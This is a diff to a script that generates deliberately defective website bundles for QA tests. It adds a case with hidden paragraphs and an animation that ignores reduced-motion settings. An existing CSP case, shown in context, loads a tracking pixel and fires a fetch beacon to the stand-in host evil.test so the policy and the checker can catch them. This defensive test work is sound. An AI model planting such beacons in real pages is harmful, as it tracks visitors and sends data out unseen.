@@ -1,8 +1,9 @@
 /**
- * Writes the three SEEDED-DEFECT bundles the QA tests and evidence use (fixtures/qa/bundles/*.json). Each is the `restaurant` corpus site with
+ * Writes the SEEDED-DEFECT bundles the QA tests and evidence use (fixtures/qa/bundles/*.json). Each is the `restaurant` corpus site with
  * ONE added section, and is a valid bundle (the contract does not forbid any of these; they are what the QA worker exists to catch):
  *   seeded-overflow     a banner with `min-width: 390px` inside the 24px page gutter: 24px past a 390px phone, 54px past a 360px phone (the real defect: AI pages overflowed 390px by 16-31px)
  *   seeded-unfilled-slot an image slot (`chef-portrait`) whose asset has source.kind "none", while every other slot is bound
+ *   seeded-motion       three paragraphs that start at opacity 0 with no script or reduced-motion override (they never show), plus an infinite animation that ignores reduced motion
  *   seeded-csp          css and js that try to load https://evil.test (a background image, a fetch): the CSP blocks both, the page must report them
  *   npx tsx scripts/gen-qa-bundle-fixtures.ts
  */
@@ -52,6 +53,15 @@ const cases: Record<string, { description: string; bundle: Bundle }> = {
       '<div class="wrap"><p class="tracker">Thank you for visiting.</p></div>',
       '\n.tracker{background-image:url("https://evil.test/pixel.png");background-repeat:no-repeat}',
       '\n(function(){try{fetch("https://evil.test/beacon?x=1").catch(function(){});}catch(e){}})();',
+    ),
+  },
+  "seeded-motion": {
+    description: "Restaurant corpus site plus three paragraphs that start at opacity 0 with no script and no reduced-motion override (they never show), and an infinite animation that ignores prefers-reduced-motion. Seeded defects for QA_MOTION_HIDES_CONTENT (error from three blocks) and QA_MOTION_IGNORES_REDUCED (warning).",
+    bundle: withSection(
+      { ...base, assets: bound(base) },
+      "motion",
+      '<div class="wrap"><div class="ambient" aria-hidden="true"></div><p class="rv">Our story begins in a small kitchen in Enugu.</p><p class="rv">Every stew is cooked slowly, the way our mothers did.</p><p class="rv">Come hungry and leave with a full heart.</p></div>',
+      "\n.rv{opacity:0;transform:translateY(24px)}\n.ambient{width:40px;height:40px;background:var(--gold);animation:spin 8s linear infinite}\n@keyframes spin{to{transform:rotate(360deg)}}",
     ),
   },
 };
